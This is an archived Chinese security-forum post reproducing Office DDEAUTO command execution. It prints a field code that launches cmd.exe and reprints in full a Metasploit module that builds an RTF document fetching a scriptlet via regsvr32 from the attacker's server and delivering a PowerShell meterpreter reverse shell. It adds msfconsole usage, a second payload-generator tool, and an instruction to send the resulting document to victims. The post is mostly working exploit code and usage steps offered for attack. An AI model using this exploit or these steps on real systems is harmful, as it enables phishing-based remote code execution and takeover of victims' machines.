@@ -1,0 +1,214 @@
+<!doctype html><html lang="zh-CN"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="referrer" content="no-referrer"><meta http-equiv="Content-Security-Policy" content="default-src 'none'; img-src 'self' file:; style-src 'self' 'unsafe-inline'; script-src 'self'; base-uri 'none'; form-action 'self' file:">
+<title>Office DDE漏洞利用复现 · ParrotSec 中文社区</title><link rel="icon" href="../../../uploads/default/original/1X/eb84ebb9b07176c8f852466e6c8b17a1e4495f96.png"><link rel="stylesheet" href="../../../style.css"><script src="../../../base.js"></script>
+</head><body><svg xmlns="http://www.w3.org/2000/svg" style="display:none">
+<symbol id="search" viewBox="0 0 24 24"><circle cx="10" cy="10" r="7.6"/><path d="m16 16 6 6"/></symbol>
+<symbol id="sun" viewBox="0 0 24 24"><circle cx="12" cy="12" r="5"/><path d="M12 1v3m0 16v3M1 12h3m16 0h3M4 4l2 2m12 12 2 2M4 20l2-2M18 6l2-2"/></symbol>
+<symbol id="moon" viewBox="0 0 24 24"><path d="M21 14.5A9.7 9.7 0 0 1 9.5 3 9.5 9.5 0 1 0 21 14.5Z"/></symbol>
+<symbol id="heart" viewBox="0 0 24 24"><path d="M12 21S2 14.6 2 8a5.4 5.4 0 0 1 10-2 5.4 5.4 0 0 1 10 2c0 6.6-10 13-10 13Z"/></symbol>
+<symbol id="reply" viewBox="0 0 24 24"><path d="M5 17a8 8 0 0 1-3-6c0-5 4-8 10-8s10 3.5 10 8-4 8-10 8q-1.5 0-3-.4L4 21Z"/></symbol>
+<symbol id="shuffle" viewBox="0 0 24 24"><path d="M2 5h3c6 0 7 14 13 14h4m-3-3 3 3-3 3M2 19h3c6 0 7-14 13-14h4m-3-3 3 3-3 3"/></symbol></svg><header class="top"><div class="wrap bar"><a class="brand" href="../../../archive.html"><img src="../../../uploads/default/original/1X/505ecd3c18e525c1e7c4433f0c0c98382d1ba53a.png" alt="">ParrotSec<span>中文社区</span></a>
+<form role="search" action="../../../archive.html"><svg aria-hidden="true"><use href="#search"/></svg><input name="q" type="search" aria-label="搜索主题、回复或作者" placeholder="搜索主题、回复或作者" autocomplete="off"></form><button class="mode" aria-label="切换到浅色"><svg aria-hidden="true"><use href="#sun"/></svg></button></div></header><main class="wrap thread"><nav class="crumbs"><a href="../../../archive.html">← 全部主题</a> / <a href="../../../archive.html?cat=7"><i class="dot" style="background:#6694ec"></i>渗透测试相关</a></nav><h1>Office DDE漏洞利用复现</h1>
+<div class="summary">2018-03-21　·　0 条回复　·　1,900 次浏览</div><article id="p1" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/1X/6acce86d65977cbbdea477b907e96f59d7641bc0.png" alt=""><a class="author" href="../../../archive.html?author=Akira">Akira</a><time class="stamp">2018-03-21 12:49</time><a href="#p1" class="number">#1</a></div><div class="text"><h1>在Office文档中利用DDE执行命令</h1>
+<p>Windows提供了应用程序间数据传输的若干种方法。</p>
+<p>其中一种就是使用动态数据交换（DDE）协议。DDE协议是一套消息和指示的集合。通过发送消息以及共享内存实现应用程序的数据共享和交换。应用程序可以使用DDE协议实现一次性数据传输以及持续的数据交换（当新数据可用时，应用程序发送更新通知给另一个应用程序）。</p>
+<p>基于宏的文档攻击技术一直是主流，虽然需要用户主动进行确认，但是攻击的成功率依然非常的高。不过，近段时间来，使用Office DDEAUTO技术来传播恶意文件的方法已经越来越流行。</p>
+<p>在MSWord和MSExcel里，可以使用DDE来执行命令</p>
+<h1>复现过程:</h1>
+<p>新建一个Word文档，通过Ctrl+F9添加一个域，然后修改域代码为：</p>
+<pre><code>{ DDEAUTO “c:\\windows\\system32\\cmd.exe” "/k calc.exe" }
+</code></pre>
+<p><a class="photo" href="../../../uploads/default/original/1X/11575048c39076f56719c8f6a4812899adfb2f8d.jpg" rel="noopener noreferrer nofollow ugc"><img alt="image" loading="lazy" src="../../../uploads/default/original/1X/11575048c39076f56719c8f6a4812899adfb2f8d.jpg" width="554"></a></p>
+<p><code>DDEAUTO</code>关键字指示Word这是一个DDE域，并且在打开文档时自动执行域代码。在域代码中，紧跟<code>DDEAUTO</code>关键字后面的是要执行的可执行程序的路径，后面跟随的是可执行程序的参数</p>
+<p>保存文档之后双击打开</p>
+<p></p><div class=""><a class="photo" href="../../../uploads/default/original/1X/f56307dea5de50cf2d7b8ddf1d99c4d3cda33bb6.png" title="image.png" rel="noopener noreferrer nofollow ugc"><img alt="image" loading="lazy" src="../../../uploads/default/original/1X/f56307dea5de50cf2d7b8ddf1d99c4d3cda33bb6.png" width="631"></a></div><br>
+<div class=""><a class="photo" href="../../../uploads/default/original/1X/960d1785fa32aa4d951f3f89b9e93a4ddef57bb0.png" title="image.png" rel="noopener noreferrer nofollow ugc"><img alt="image" loading="lazy" src="../../../uploads/default/original/1X/960d1785fa32aa4d951f3f89b9e93a4ddef57bb0.png" width="631"></a></div><br>
+<div class=""><a class="photo" href="../../../uploads/default/original/1X/7d07c7a2aa4dd7b9c3d9130b3ce15f5361d449a0.png" title="image.png" rel="noopener noreferrer nofollow ugc"><img alt="image" loading="lazy" src="../../../uploads/default/original/1X/7d07c7a2aa4dd7b9c3d9130b3ce15f5361d449a0.png" width="631"></a></div>
+<p>除了运行计算器之外还可以调用其他程序，配合PowerShell或者各类脚本程序的强大能力，可以下载或者释放恶意payload</p>
+<p>如使用msf配合生成恶意office文档</p>
+<p>Exp: <a href="https://www.exploit-db.com/exploits/43338/" rel="noopener noreferrer nofollow ugc">https://www.exploit-db.com/exploits/43338/</a></p>
+<pre><code>##
+# This module requires Metasploit: https://metasploit.com/download
+# Current source: https://github.com/rapid7/metasploit-framework
+##
+ 
+ 
+class MetasploitModule  &lt; Msf::Exploit::Remote
+  Rank = ManualRanking
+ 
+  include Msf::Exploit::Remote::HttpServer
+  include Msf::Exploit::FILEFORMAT
+  include Msf::Exploit::Powershell
+  include Msf::Exploit::EXE
+ 
+  def initialize(info  = {})
+    super(update_info(info,
+      'Name' =&gt; 'Microsoft Office DDE Payload Delivery',
+      'Description' =&gt; %q{
+        This module generates an DDE command to place within
+        a word document, that when executed, will retrieve a HTA payload
+        via HTTP from an web server.
+      },
+      'Author' =&gt; 'mumbai',
+      'License' =&gt; MSF_LICENSE,
+      'DisclosureDate' =&gt; 'Oct 9 2017',
+      'References' =&gt; [
+        ['URL', 'https://gist.github.com/xillwillx/171c24c8e23512a891910824f506f563'],
+        ['URL', 'https://sensepost.com/blog/2017/macro-less-code-exec-in-msword/']
+      ],
+      'Arch' =&gt; [ARCH_X86, ARCH_X64],
+      'Platform' =&gt; 'win',
+      'Stance' =&gt; Msf::Exploit::Stance::Aggressive,
+      'Targets' =&gt;
+        [
+          ['Microsoft Office', {} ],
+        ],
+      'DefaultTarget' =&gt; 0,
+      'Payload' =&gt; {
+        'DisableNops' =&gt; true
+      },
+      'DefaultOptions' =&gt; {
+        'DisablePayloadHandler' =&gt; false,
+        'PAYLOAD' =&gt; 'windows/meterpreter/reverse_tcp',
+        'EXITFUNC' =&gt; 'thread'
+      }
+    ))
+    register_options([
+      OptString.new("FILENAME", [true, "Filename to save as", "msf.rtf"]),
+      OptPath.new("INJECT_PATH", [false, "Path to file to inject", nil])
+    ])
+  end
+ 
+  def gen_psh(url, *method)
+    ignore_cert = Rex::Powershell::PshMethods.ignore_ssl_certificate if ssl
+ 
+    if method.include? 'string'
+      download_string = datastore['PSH-Proxy'] ? (Rex::Powershell::PshMethods.proxy_aware_download_and_exec_string(url)) : (Rex::Powershell::PshMethods.download_and_exec_string(url))
+    else
+      # Random filename to use, if there isn't anything set
+      random = "#{rand_text_alphanumeric 8}.exe"
+      # Set filename (Use random filename if empty)
+      filename = datastore['BinaryEXE-FILENAME'].blank? ? random : datastore['BinaryEXE-FILENAME']
+ 
+      # Set path (Use %TEMP% if empty)
+      path = datastore['BinaryEXE-PATH'].blank? ? "$env:temp" : %Q('#{datastore['BinaryEXE-PATH']}')
+ 
+      # Join Path and Filename
+      file = %Q(echo (#{path}+'\\#{filename}'))
+ 
+      # Generate download PowerShell command
+      download_string = Rex::Powershell::PshMethods.download_run(url, file)
+    end
+ 
+    download_and_run = "#{ignore_cert}#{download_string}"
+ 
+    # Generate main PowerShell command
+    return generate_psh_command_line(noprofile: true, windowstyle: 'hidden', command: download_and_run)
+  end
+ 
+  def on_request_uri(cli, _request)
+    if _request.raw_uri =~ /\.sct$/
+      print_status("Handling request for .sct from #{cli.peerhost}")
+      payload = gen_psh("#{get_uri}", "string")
+      data = gen_sct_file(payload)
+      send_response(cli, data, 'Content-Type' =&gt; 'text/plain')
+    else
+      print_status("Delivering payload to #{cli.peerhost}...")
+      p = regenerate_payload(cli)
+      data = cmd_psh_payload(p.encoded,
+                       payload_instance.arch.first,
+                       remove_comspec: true,
+                       exec_in_place: true
+      )
+      send_response(cli, data, 'Content-Type' =&gt; 'application/octet-stream')
+    end
+  end
+ 
+ 
+  def rand_class_id
+    "#{Rex::Text.rand_text_hex 8}-#{Rex::Text.rand_text_hex 4}-#{Rex::Text.rand_text_hex 4}-#{Rex::Text.rand_text_hex 4}-#{Rex::Text.rand_text_hex 12}"
+  end
+ 
+ 
+  def gen_sct_file(command)
+    # If the provided command is empty, a correctly formatted response is still needed (otherwise the system raises an error).
+    if command == ''
+      return %{&lt;?XML version="1.0"?&gt;&lt;scriptlet&gt;&lt;registration progid="#{Rex::Text.rand_text_alphanumeric 8}" classid="{#{rand_class_id}}"&gt;&lt;/registration&gt;&lt;/scriptlet&gt;}
+    # If a command is provided, tell the target system to execute it.
+    else
+      return %{&lt;?XML version="1.0"?&gt;&lt;scriptlet&gt;&lt;registration progid="#{Rex::Text.rand_text_alphanumeric 8}" classid="{#{rand_class_id}}"&gt;&lt;script&gt;&lt;![CDATA[ var r = new ActiveXObject("WScript.Shell").Run("#{command}",0);]]&gt;&lt;/script&gt;&lt;/registration&gt;&lt;/scriptlet&gt;}
+    end
+  end
+ 
+  def retrieve_header(filename)
+    if (not datastore['INJECT_PATH'].nil?)
+      path = "#{datastore['INJECT_PATH']}"
+    else
+      path = nil
+    end
+    if (not path.nil?)
+      if ::File.file?(path)
+        ::File.open(path, 'rb') do |fd|
+          header = fd.read(fd.stat.size).split('{\*\datastore').first
+          header = header.to_s
+          print_status("Injecting #{path}...")
+          return header
+        end
+      else
+        header = '{\rtf1\ansi\ansicpg1252\deff0\nouicompat\deflang1033{\fonttbl{\f0\fnil\fcharset0 Calibri;}}' + "\n"
+        header &lt;&lt; '{\*\generator Riched20 6.3.9600}\viewkind4\uc1' + "\n"
+        header &lt;&lt; '\pard\sa200\sl276\slmult1\f0\fs22\lang9' + "\n"
+      end
+    else
+      header = '{\rtf1\ansi\ansicpg1252\deff0\nouicompat\deflang1033{\fonttbl{\f0\fnil\fcharset0 Calibri;}}' + "\n"
+      header &lt;&lt; '{\*\generator Riched20 6.3.9600}\viewkind4\uc1' + "\n"
+      header &lt;&lt; '\pard\sa200\sl276\slmult1\f0\fs22\lang9' + "\n"
+    end
+    return header
+  end
+ 
+  def create_rtf
+    #
+    header = retrieve_header(datastore['FILENAME'])
+    field_class = '{\field{\*\fldinst {\rtlch\fcs1 \af31507 \ltrch\fcs0 \insrsid3807165  '
+    field_class &lt;&lt; "DDEAUTO C:\\\\\\\\Programs\\\\\\\\Microsoft\\\\\\\\Office\\\\\\\\MSword.exe\\\\\\\\..\\\\\\\\..\\\\\\\\..\\\\\\\\..\\\\\\\\Windows\\\\\\\\System32\\\\\\\\cmd.exe \"/c regsvr32 /s /n /u /i:#{get_uri}.sct scrobj.dll\" }}"
+    field_class &lt;&lt; '{\fldrslt }}\sectd \ltrsect\linex0\endnhere\sectlinegrid360\sectdefaultcl\sftnbj {\rtlch\fcs1 \af31507 \ltrch\fcs0' + "\n"
+    field_class &lt;&lt; '\insrsid5790315' + "\n"
+    field_class &lt;&lt; '\par }'
+    footer =  '}}' # footer
+    rtf = header + field_class + footer
+    rtf
+  end
+ 
+  def primer
+    file_create(create_rtf)
+  end
+end
+</code></pre>
+<p>将exp保存到msf的modules目录下/poctest文件夹</p>
+<p>执行<code>reload_all</code>重新加载模块</p>
+<p>使用模块</p>
+<pre><code>use exploit/poctest/43338
+set LHOST 192.168.40.133
+exploit
+</code></pre>
+<p><a class="photo" href="../../../uploads/default/original/1X/dc6cd06662a3afd8698fdfeb056c9657d2a8ee81.jpg" rel="noopener noreferrer nofollow ugc"><img alt="image" loading="lazy" src="../../../uploads/default/original/1X/dc6cd06662a3afd8698fdfeb056c9657d2a8ee81.jpg" width="534"></a></p>
+<p>在目标机器执行该文件，仍然全部选是</p>
+<p><a class="photo" href="../../../uploads/default/original/1X/127497dc8e52591b9345cbb5ee9ab9a1bb6ed469.jpg" rel="noopener noreferrer nofollow ugc"><img alt="image" loading="lazy" src="../../../uploads/default/original/1X/127497dc8e52591b9345cbb5ee9ab9a1bb6ed469.jpg" width="554"></a><br>
+收到shell</p>
+<h1>利用工具2:</h1>
+<pre><code>pip install  lxml
+
+git clone https://github.com/0xdeadbeefJERKY/Office-DDE-Payloads.git
+</code></pre>
+<p>执行<code>python ddeword.py</code><br>
+然后输入payload<br>
+<a class="photo" href="../../../uploads/default/original/1X/3d64516d6b19a15ed1574f3b2eff857648692c43.jpg" rel="noopener noreferrer nofollow ugc"><img alt="image" loading="lazy" src="../../../uploads/default/original/1X/3d64516d6b19a15ed1574f3b2eff857648692c43.jpg" width="554"></a></p>
+<p>在outlook文件夹下会生成具有恶意代码的doc文档</p>
+<p><a class="photo" href="../../../uploads/default/original/1X/6330b95065aff8e9c4e95d2a75197808c5cde583.png" rel="noopener noreferrer nofollow ugc"><img alt="image" loading="lazy" src="../../../uploads/default/original/1X/6330b95065aff8e9c4e95d2a75197808c5cde583.png" width="382"></a></p>
+<p>将payload-final.docx发送给受害者<br>
+受害者按打开后进行如之前一样的选择即可执行恶意代码</p>
+<h1>总结</h1>
+<p>该攻击方法需要用户交互。但是，由于安全意识的缺乏，无论是企业里还是个人用户，依然有大量的用户中招。同时微软也表示，DDEAUTO技术并非漏洞而是正常的功能，因此并不打算修复该问题。因此可以推测，该方法会在很长时间里成为文档攻击的主流。</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article>
+<nav class="prevnext"><a href="../../../archive.html?cat=7">← 返回板块</a><a href="#p1">回到首帖 ↑</a></nav></main>
+<dialog aria-label="查看原图"><img alt=""><a target="_blank" rel="noopener">打开原图 ↗</a><button>关闭</button></dialog><footer class="wrap foot"><a href="../../../index.html">parrotsec-cn.org　·　2017 — 2026</a><a href="../../../all.html">主题总目</a><a href="https://github.com/ParrotSec-CN" rel="noopener noreferrer">GitHub ↗</a></footer></body></html>
